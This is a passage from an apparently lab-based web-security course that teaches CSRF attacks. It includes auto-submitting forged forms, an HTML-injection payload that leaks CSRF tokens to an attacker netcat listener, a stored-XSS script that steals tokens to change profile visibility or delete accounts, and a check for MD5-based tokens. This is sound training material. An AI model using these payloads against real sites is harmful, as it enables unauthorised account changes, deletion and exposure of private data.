+<img class="md-image" src="../../assets/media/61/61106d2802000f01.webp" alt="HTML form with hidden inputs for email, telephone, and country, and a script to auto-submit." width="1600" height="500" loading="lazy" decoding="async" data-full="../../assets/media/61/61106d2802000f01.webp" data-caption="HTML form with hidden inputs for email, telephone, and country, and a script to auto-submit."></p>
+<p>We can serve the page above from our attacking machine as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python -m http.server 1337
+Serving HTTP on 0.0.0.0 port 1337 (http://0.0.0.0:1337/) ...
+</code></pre></div><p>No need for a proxy at this time, so don't make your browser go through Burp Suite. Restore the browser's original proxy settings.</p>
+<p>While still logged in as Ela Stienen, open a new tab and visit the page you are serving from your attacking machine <code>http://&lt;VPN/TUN Adapter IP&gt;:1337/notmalicious.html</code>. You will notice that Ela Stienen's profile details will change to the ones we specified in the HTML page we are serving.</p>
+<p><img class="md-image" src="../../assets/media/26/268830a25f31bacc.webp" alt="Profile page for Ela Stienen with email, telephone, and country fields." width="1312" height="893" loading="lazy" decoding="async" data-full="../../assets/media/26/268830a25f31bacc.webp" data-caption="Profile page for Ela Stienen with email, telephone, and country fields."></p>
+<p>Our assumption that there is no CSRF protection in the application was correct. We were able to change Ela Stienen's profile details via a cross-site request.</p>
+<p>We can now use the malicious web page we crafted to execute CSRF attacks against other users.</p>
+<p>Next, we will cover how we can attack applications that feature anti-CSRF mechanisms.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Cross-Site Request Forgery (GET-based)<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Similar to how we can extract session cookies from applications that do not utilize SSL encryption, we can do the same regarding CSRF tokens included in unencrypted requests.</p>
+<p>Let us see an example.</p>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon, then use the provided Pwnbox or a local VM with the supplied VPN key to be able to reach the target application and follow along. Then, configure the specified vhost (<code>csrf.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://csrf.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: heavycat106</li>
+<li>Password: rocknrol</li>
+</ul>
+<p>This is an account that we created to look at the application's functionality.</p>
+<p>Now, browse Julie Rogers' profile and click <em>Save</em>. You should see the below.
+<img class="md-image" src="../../assets/media/8f/8f148584d12beb61.webp" alt="Confirmation prompt to save changes with telephone, country, and email details." width="1314" height="845" loading="lazy" decoding="async" data-full="../../assets/media/8f/8f148584d12beb61.webp" data-caption="Confirmation prompt to save changes with telephone, country, and email details."></p>
+<p>Activate burp suite's proxy (<em>Intercept On</em>) and configure your browser to go through it. Now click <em>Save</em> again.</p>
+<p>You should see the below.</p>
+<p><img class="md-image" src="../../assets/media/8d/8dfe86e0897832ec.webp" alt="Burp Suite showing a GET request to save user data with parameters for telephone, country, CSRF token, and email." width="1537" height="553" loading="lazy" decoding="async" data-full="../../assets/media/8d/8dfe86e0897832ec.webp" data-caption="Burp Suite showing a GET request to save user data with parameters for telephone, country, CSRF token, and email."></p>
+<p>The CSRF token is included in the GET request.</p>
+<p>Let us simulate an attacker on the local network that sniffed the abovementioned request and wants to deface Julie Rogers' profile through a CSRF attack. Of course, they could have just performed a session hijacking attack using the sniffed session cookie.</p>
+<p>First, create and serve the below HTML page. Save it as <code>notmalicious_get.html</code></p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">html</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"submitMe"</span> <span class="hljs-attr">action</span>=<span class="hljs-string">"http://csrf.htb.net/app/save/julie.rogers@example.com"</span> <span class="hljs-attr">method</span>=<span class="hljs-string">"GET"</span>&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"email"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"attacker@htb.net"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"telephone"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"<span class="hljs-symbol">&amp;#40;</span>227<span class="hljs-symbol">&amp;#41;</span><span class="hljs-symbol">&amp;#45;</span>750<span class="hljs-symbol">&amp;#45;</span>8112"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"country"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"CSRF_POC"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"action"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"save"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"csrf"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"30e7912d04c957022a6d3072be8ef67e52eda8f2"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"submit"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"Submit request"</span> /&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+      <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"submitMe"</span>).<span class="hljs-title function_">submit</span>()
+    </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+  <span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre></div><p>Notice that the CSRF token's value above is the same as the CSRF token's value in the captured/"sniffed" request.</p>
+<p>If you are wondering how we came up with the above form based on the intercepted GET request, please study the following resource <a href="https://developer.mozilla.org/en-US/docs/Learn/Forms/Sending_and_retrieving_form_data" target="_blank" rel="noopener noreferrer">Sending form data</a></p>
+<p>You can serve the page above from your attacking machine as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python -m http.server 1337
+Serving HTTP on 0.0.0.0 port 1337 (http://0.0.0.0:1337/) ...
+</code></pre></div><p>While still logged in as Julie Rogers, open a new tab and visit the page you are serving from your attacking machine <code>http://&lt;VPN/TUN Adapter IP&gt;:1337/notmalicious_get.html</code>. You will notice that Julie Rogers' profile details will change to the ones we specified in the HTML page you are serving.</p>
+<p><img class="md-image" src="../../assets/media/cb/cb4fcb9503bd96a0.webp" alt="Profile page for Julie Rogers with email, telephone, and country fields." width="1314" height="897" loading="lazy" decoding="async" data-full="../../assets/media/cb/cb4fcb9503bd96a0.webp" data-caption="Profile page for Julie Rogers with email, telephone, and country fields."></p>
+<p>In the next section, we will attack an application submitting the CSRF token via POST without having to reside in the local network.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Cross-Site Request Forgery (POST-based)<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The vast majority of applications nowadays perform actions through POST requests. Subsequently, CSRF tokens will reside in POST data. Let us attack such an application and try to find a way to leak the CSRF token so that we can mount a CSRF attack.</p>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>csrf.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://csrf.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: heavycat106</li>
+<li>Password: rocknrol</li>
+</ul>
+<p>This is an account that we created to look at the application's functionality.</p>
+<p>After authenticating as a user, you'll notice that you can delete your account. Let us see how one could steal the user's CSRF-Token by exploiting an HTML Injection/XSS Vulnerability.</p>
+<p>Click on the "Delete" button. You will get redirected to <code>/app/delete/&lt;your-email&gt;</code></p>
+<p><img class="md-image" src="../../assets/media/79/795bc829204e12a1.webp" alt="Confirmation prompt to delete account with email julie.rogers@example.com." width="1167" height="669" loading="lazy" decoding="async" data-full="../../assets/media/79/795bc829204e12a1.webp" data-caption="Confirmation prompt to delete account with email julie.rogers@example.com."></p>
+<p>Notice that the email is reflected on the page. Let us try inputting some HTML into the <em>email</em> value, such as:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">h1</span>&gt;</span>h1<span class="hljs-tag">&lt;<span class="hljs-name">u</span>&gt;</span>underline&lt;%2fu&gt;&lt;%2fh1&gt;
+</code></pre></div><p><img class="md-image" src="../../assets/media/97/977386946497d853.webp" alt="Confirmation prompt to delete account with email h1underline." width="1180" height="671" loading="lazy" decoding="async" data-full="../../assets/media/97/977386946497d853.webp" data-caption="Confirmation prompt to delete account with email h1underline."></p>
+<p>If you inspect the source (<code>Ctrl+U</code>), you will notice that our injection happens before a <code>single quote</code>. We can abuse this to leak the CSRF-Token.</p>
+<p><img class="md-image" src="../../assets/media/94/941e51c549ac8a37.webp" alt="HTML source code showing an underlined heading and hidden CSRF input." width="1535" height="665" loading="lazy" decoding="async" data-full="../../assets/media/94/941e51c549ac8a37.webp" data-caption="HTML source code showing an underlined heading and hidden CSRF input."></p>
+<p>Let us first instruct Netcat to listen on port 8000, as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nlvp 8000
+listening on [any] 8000 ...
+</code></pre></div><p>Now we can get the CSRF token via sending the below payload to our victim.</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html">&lt;table%20background='%2f%2f&lt;VPN/TUN Adapter IP&gt;:PORT%2f
+</code></pre></div><p>While still logged in as Julie Rogers, open a new tab and visit <code>http://csrf.htb.net/app/delete/%3Ctable background='%2f%2f&lt;VPN/TUN Adapter IP&gt;:8000%2f</code>. You will notice a connection being made that leaks the CSRF token.</p>
+<p><img class="md-image" src="../../assets/media/7b/7bea4f0cba771964.webp" alt="Terminal output showing netcat listening on port 8000, receiving a GET request with a hidden CSRF token." width="1336" height="644" loading="lazy" decoding="async" data-full="../../assets/media/7b/7bea4f0cba771964.webp" data-caption="Terminal output showing netcat listening on port 8000, receiving a GET request with a hidden CSRF token."></p>
+<p>Since the attack was successful against our test account, we can do the same against any account of our choosing.</p>
+<p>We remind you that this attack does not require the attacker to reside in the local network. HTML Injection is used to leak the victim's CSRF token remotely!</p>
+<p>Next, we will cover how you can chain XSS and CSRF to attack a user's session.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>XSS &amp; CSRF Chaining<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Sometimes, even if we manage to bypass CSRF protections, we may not be able to create cross-site requests due to some sort of same origin/same site restriction. If this is the case, we can try chaining vulnerabilities to get the end result of CSRF.</p>
+<p>Let us provide you with a practical example.</p>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>minilab.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://minilab.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: crazygorilla983</li>
+<li>Password: pisces</li>
+</ul>
+<p>This is an account that we created to look at the application's functionality.</p>
+<p>Some facts about the application:</p>
+<ul>
+<li>The application features same origin/same site protections as anti-CSRF measures (through a server configuration - you won't be able to actually spot it)</li>
+<li>The application's <em>Country</em> field is vulnerable to stored XSS attacks (like we saw in the <em>Cross-Site Scripting (XSS)</em> section)</li>
+</ul>
+<p>Malicious cross-site requests are out of the equation due to the same origin/same site protections. We can still perform a CSRF attack through the stored XSS vulnerability that exists. Specifically, we will leverage the stored XSS vulnerability to issue a state-changing request against the web application. A request through XSS will bypass any same origin/same site protection since it will derive from the same domain!</p>
+<p>Now it is time to develop the appropriate JavaScript payload to place within the <em>Country</em> field of Ela Stienen's profile.</p>
+<p>Let us target the <em>Change Visibility</em> request because a successful CSRF attack targeting <em>Change Visibility</em> can cause the disclosure of a private profile.</p>
+<p>First, we need to intercept the related request.</p>
+<p>Run Burp Suite as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">burpsuite
+</code></pre></div><p>By browsing the application, we notice that Ela Stienen can't share her profile. This is because her profile is <em>private</em>. Let us change that by clicking "Change Visibility."</p>
+<p>Then, activate Burp Suite's proxy (<em>Intercept On</em>) and configure your browser to go through it. Now click <em>Make Public!</em>.</p>
+<p><img class="md-image" src="../../assets/media/6e/6ee27260872c0ed9.webp" alt="Confirmation prompt to change visibility with 'Make Public' and 'Go back' buttons." width="529" height="132" loading="lazy" decoding="async" data-full="../../assets/media/6e/6ee27260872c0ed9.webp" data-caption="Confirmation prompt to change visibility with 'Make Public' and 'Go back' buttons."></p>
+<p>You should see the below inside Burp Suite's proxy.</p>
+<p><img class="md-image" src="../../assets/media/b1/b1156c152dbad67d.webp" alt="Burp Suite showing a POST request to change visibility with CSRF token and action parameter." width="1537" height="635" loading="lazy" decoding="async" data-full="../../assets/media/b1/b1156c152dbad67d.webp" data-caption="Burp Suite showing a POST request to change visibility with CSRF token and action parameter."></p>
+<p>Forward all requests so that Ela Stienen's profile becomes public.</p>
+<p>Let us focus on the payload we should specify in the <em>Country</em> field of Ela Stienen's profile to successfully execute a CSRF attack that will change the victim's visibility settings (From private to public and vice versa).</p>
+<p>The payload we should specify can be seen below.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;script&gt;
+<span class="hljs-keyword">var</span> req = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+req.<span class="hljs-property">onload</span> = handleResponse;
+req.<span class="hljs-title function_">open</span>(<span class="hljs-string">'get'</span>,<span class="hljs-string">'/app/change-visibility'</span>,<span class="hljs-literal">true</span>);
+req.<span class="hljs-title function_">send</span>();
+<span class="hljs-keyword">function</span> <span class="hljs-title function_">handleResponse</span>(<span class="hljs-params">d</span>) {
+    <span class="hljs-keyword">var</span> token = <span class="hljs-variable language_">this</span>.<span class="hljs-property">responseText</span>.<span class="hljs-title function_">match</span>(<span class="hljs-regexp">/name="csrf" type="hidden" value="(\w+)"/</span>)[<span class="hljs-number">1</span>];
+    <span class="hljs-keyword">var</span> changeReq = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    changeReq.<span class="hljs-title function_">open</span>(<span class="hljs-string">'post'</span>, <span class="hljs-string">'/app/change-visibility'</span>, <span class="hljs-literal">true</span>);
+    changeReq.<span class="hljs-title function_">setRequestHeader</span>(<span class="hljs-string">'Content-Type'</span>, <span class="hljs-string">'application/x-www-form-urlencoded'</span>);
+    changeReq.<span class="hljs-title function_">send</span>(<span class="hljs-string">'csrf='</span>+token+<span class="hljs-string">'&amp;action=change'</span>);
+};
+&lt;/script&gt;
+</code></pre></div><p>Let us break things down for you.</p>
+<p>Firstly we put the entire script in <code>&lt;script&gt;</code> tags, so it gets executed as valid JavaScript; otherwise, it will be rendered as text.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> req = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+req.<span class="hljs-property">onload</span> = handleResponse;
+req.<span class="hljs-title function_">open</span>(<span class="hljs-string">'get'</span>,<span class="hljs-string">'/app/change-visibility'</span>,<span class="hljs-literal">true</span>);
+req.<span class="hljs-title function_">send</span>();
+</code></pre></div><p>The script snippet above creates an ObjectVariable called <em>req</em>, which we will be using to generate a request. <em>var req = new XMLHttpRequest();</em> is allowing us to get ready to send HTTP requests.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">req.<span class="hljs-property">onload</span> = handleResponse;
+</code></pre></div><p>In the script snippet above, we see the <em>onload</em> event handler, which will perform an action once the page has been loaded. This action will be related to the <em>handleResponse</em> function that we will define later.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">req.<span class="hljs-title function_">open</span>(<span class="hljs-string">'get'</span>,<span class="hljs-string">'/app/change-visibility'</span>,<span class="hljs-literal">true</span>);
+</code></pre></div><p>In the script snippet above, we pass three arguments. <em>get</em> which is the request method, the targeted path <em>/app/change-visibility</em> and then <em>true</em> which will continue the execution.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">req.<span class="hljs-title function_">send</span>();
+</code></pre></div><p>The script snippet above will send everything we constructed in the HTTP request.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">function</span> <span class="hljs-title function_">handleResponse</span>(<span class="hljs-params">d</span>) {
+    <span class="hljs-keyword">var</span> token = <span class="hljs-variable language_">this</span>.<span class="hljs-property">responseText</span>.<span class="hljs-title function_">match</span>(<span class="hljs-regexp">/name="csrf" type="hidden" value="(\w+)"/</span>)[<span class="hljs-number">1</span>];
+    <span class="hljs-keyword">var</span> changeReq = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    changeReq.<span class="hljs-title function_">open</span>(<span class="hljs-string">'post'</span>, <span class="hljs-string">'/app/change-visibility'</span>, <span class="hljs-literal">true</span>);
+    changeReq.<span class="hljs-title function_">setRequestHeader</span>(<span class="hljs-string">'Content-Type'</span>, <span class="hljs-string">'application/x-www-form-urlencoded'</span>);
+    changeReq.<span class="hljs-title function_">send</span>(<span class="hljs-string">'csrf='</span>+token+<span class="hljs-string">'&amp;action=change'</span>);
+};
+</code></pre></div><p>The script snippet above defines a function called <em>handleResponse</em>.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> token = <span class="hljs-variable language_">this</span>.<span class="hljs-property">responseText</span>.<span class="hljs-title function_">match</span>(<span class="hljs-regexp">/name="csrf" type="hidden" value="(\w+)"/</span>)[<span class="hljs-number">1</span>];
+</code></pre></div><p>The script snippet above defines a variable called <em>token</em>, which gets the value of <em>responseText</em> from the page we specified earlier in our request. <code>/name="csrf" type="hidden" value="(\w+)"/)[1];</code> looks for a hidden input field called <em>csrf</em> and \w+ matches one or more alphanumeric characters. In some cases, this may be different, so let us look at how you can identify the name of a hidden value or check if it is actually "CSRF".</p>
+<p>Open Web Developer Tools (Shift+Ctrl+I in the case of Firefox) and navigate to the <em>Inspector</em> tab. We can use the <em>search</em> functionality to look for a specific string. In our case, we look for <em>csrf</em>, and we get a result.</p>
+<p><img class="md-image" src="../../assets/media/98/986543b27291267a.webp" alt="HTML inspector showing a confirmation prompt to change visibility with 'Make Public' and 'Go back' buttons." width="1600" height="1397" loading="lazy" decoding="async" data-full="../../assets/media/98/986543b27291267a.webp" data-caption="HTML inspector showing a confirmation prompt to change visibility with 'Make Public' and 'Go back' buttons."></p>
+<p><strong>Note</strong>: If no result is returned and you are certain that CSRF tokens are in place, look through various bits of the source code or copy your current CSRF token and look for it through the search functionality. This way, you may uncover the input field name you are looking for. If you still get no results, this doesn't mean that the application employs no anti-CSRF protections. There could be another form that is protected by an anti-CSRF protection.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> changeReq = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    changeReq.<span class="hljs-title function_">open</span>(<span class="hljs-string">'post'</span>, <span class="hljs-string">'/app/change-visibility'</span>, <span class="hljs-literal">true</span>);
+    changeReq.<span class="hljs-title function_">setRequestHeader</span>(<span class="hljs-string">'Content-Type'</span>, <span class="hljs-string">'application/x-www-form-urlencoded'</span>);
+    changeReq.<span class="hljs-title function_">send</span>(<span class="hljs-string">'csrf='</span>+token+<span class="hljs-string">'&amp;action=change'</span>);
+</code></pre></div><p>The script snippet above constructs the HTTP request that we will send through a <a href="https://blog.0daylabs.com/2014/09/13/ajax-everything-you-should-know-about-xmlhttprequest/" target="_blank" rel="noopener noreferrer">XMLHttpRequest</a> object.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">changeReq.<span class="hljs-title function_">open</span>(<span class="hljs-string">'post'</span>, <span class="hljs-string">'/app/change-visibility'</span>, <span class="hljs-literal">true</span>);
+</code></pre></div><p>In the script snippet above, we change the method from GET to POST. The first request was to move us to the targeted page and the second request was to perform the wanted action.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">changeReq.<span class="hljs-title function_">setRequestHeader</span>(<span class="hljs-string">'Content-Type'</span>, <span class="hljs-string">'application/x-www-form-urlencoded'</span>);
+</code></pre></div><p>The script snippet above is setting the Content-Type to <em>application/x-www-form-urlencoded</em>.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">changeReq.<span class="hljs-title function_">send</span>(<span class="hljs-string">'csrf='</span>+token+<span class="hljs-string">'&amp;action=change'</span>);
+</code></pre></div><p>The script snippet above sends the request with one param called <em>csrf</em> having the value of the <em>token</em> variable, which is essentially the victim's CSRF token, and another parameter called <em>action</em> with the value <em>change</em>. These are the two parameters that we noticed while inspecting the targeted request through Burp.</p>
+<p><img class="md-image" src="../../assets/media/b1/b1156c152dbad67d.webp" alt="Burp Suite showing a POST request to change visibility with CSRF token and action parameter." width="1537" height="635" loading="lazy" decoding="async" data-full="../../assets/media/b1/b1156c152dbad67d.webp" data-caption="Burp Suite showing a POST request to change visibility with CSRF token and action parameter."></p>
+<p>Let us try to make a victim's profile public.</p>
+<p>First, submit the full payload to the <em>Country</em> field of Ela Stienen's profile and click "Save".</p>
+<p><img class="md-image" src="../../assets/media/fb/fbcfe14541e566a3.webp" alt="Confirmation prompt to save changes with telephone, email, and embedded script for CSRF token handling." width="595" height="658" loading="lazy" decoding="async" data-full="../../assets/media/fb/fbcfe14541e566a3.webp" data-caption="Confirmation prompt to save changes with telephone, email, and embedded script for CSRF token handling."></p>
+<p>Open a <code>New Private Window</code>, navigate to <code>http://minilab.htb.net</code> again and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: goldenpeacock467</li>
+<li>Password: topcat</li>
+</ul>
+<p>This is a user that has its profile "private." No "Share" functionality exists.</p>
+<p><img class="md-image" src="../../assets/media/7a/7a39133ba32f314c.webp" alt="Profile page for user with email, telephone, and country details, and options to save, change visibility, or delete." width="1600" height="1451" loading="lazy" decoding="async" data-full="../../assets/media/7a/7a39133ba32f314c.webp" data-caption="Profile page for user with email, telephone, and country details, and options to save, change visibility, or delete."></p>
+<p>Open a new tab and browse Ela Stienen's public profile by navigating to the link below.</p>
+<p><code>http://minilab.htb.net/profile?email=ela.stienen@example.com</code></p>
+<p>This is what the victim will come across.</p>
+<p><img class="md-image" src="../../assets/media/ea/ea75b183ced044f5.webp" alt="Profile of Ela Stienen with email, telephone, and country details." width="863" height="822" loading="lazy" decoding="async" data-full="../../assets/media/ea/ea75b183ced044f5.webp" data-caption="Profile of Ela Stienen with email, telephone, and country details."></p>
+<p>Now, if you go back to the victim's usual profile page and refresh/reload the page, you should see that his profile became "public" (notice the "Share" button that appeared).</p>
+<p><img class="md-image" src="../../assets/media/42/4253bfdcb5c87737.webp" alt="Profile of user with email, telephone, and country details, and options to save, change visibility, or delete." width="1600" height="1443" loading="lazy" decoding="async" data-full="../../assets/media/42/4253bfdcb5c87737.webp" data-caption="Profile of user with email, telephone, and country details, and options to save, change visibility, or delete."></p>
+<p>You just executed a CSRF attack through XSS, bypassing the same origin/same site protections in place!</p>
+<hr>
+<p><strong>Extra practice</strong>: Adapt the XSS payload above to delete @goldenpeacock467's account through CSRF.</p>
+<details>
+  <summary><b>Click to show answer</b></summary>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;script&gt;
+<span class="hljs-keyword">var</span> req = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+req.<span class="hljs-property">onload</span> = handleResponse;
+req.<span class="hljs-title function_">open</span>(<span class="hljs-string">'get'</span>,<span class="hljs-string">'/app/delete/mhmdth.rdyy@example.com'</span>,<span class="hljs-literal">true</span>);
+req.<span class="hljs-title function_">send</span>();
+<span class="hljs-keyword">function</span> <span class="hljs-title function_">handleResponse</span>(<span class="hljs-params">d</span>) {
+    <span class="hljs-keyword">var</span> token = <span class="hljs-variable language_">this</span>.<span class="hljs-property">responseText</span>.<span class="hljs-title function_">match</span>(<span class="hljs-regexp">/name="csrf" type="hidden" value="(\w+)"/</span>)[<span class="hljs-number">1</span>];
+    <span class="hljs-keyword">var</span> changeReq = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    changeReq.<span class="hljs-title function_">open</span>(<span class="hljs-string">'post'</span>, <span class="hljs-string">'/app/delete'</span>, <span class="hljs-literal">true</span>);
+    changeReq.<span class="hljs-title function_">setRequestHeader</span>(<span class="hljs-string">'Content-Type'</span>, <span class="hljs-string">'application/x-www-form-urlencoded'</span>);
+    changeReq.<span class="hljs-title function_">send</span>(<span class="hljs-string">'csrf='</span>+token);
+};
+&lt;/script&gt;
+</code></pre></div></details>
+<hr>
+<p>The following section will focus on identifying and bypassing weak CSRF tokens to execute CSRF attacks.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Exploiting Weak CSRF Tokens<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Often, web applications do not employ very secure or robust token generation algorithms. An example is an application that generates CSRF tokens as follows (pseudocode): <code>md5(username)</code>.</p>
+<p>How can we tell if that is the case? We can register an account, look into the requests to identify a CSRF token, and then check if the MD5 hash of the username is equal to the CSRF token's value.</p>
+<p>Let us see this in action!</p>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>csrf.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://csrf.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: goldenpeacock467</li>
+<li>Password: topcat</li>
+</ul>
+<p>Open Web Developer Tools (Shift+Ctrl+I in the case of Firefox) and focus on the <em>Network</em> tab.</p>
+<p>Back to the user's profile, press <em>Change Visibility</em> and then <em>Make Public</em>.</p>
+<p>You should see a request similar to the one below. Note the value of the CSRF token.</p>
+<p><img class="md-image" src="../../assets/media/34/346619f40a1f1850.webp" alt="Browser window showing a network request to csrf.htb.net with a 302 status, indicating a redirect." width="1404" height="771" loading="lazy" decoding="async" data-full="../../assets/media/34/346619f40a1f1850.webp" data-caption="Browser window showing a network request to csrf.htb.net with a 302 status, indicating a redirect."></p>
+<p>Execute the below command to calculate the MD5 hash of the string "goldenpeacock467" (the username).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n goldenpeacock467 | md5sum
+0bef12f8998057a7656043b6d30c90a2  -
+</code></pre></div><p>You will notice that the resulting hash is the same as the CSRF value! This means that the CSRF token is generated by MD5-hashing the username.</p>
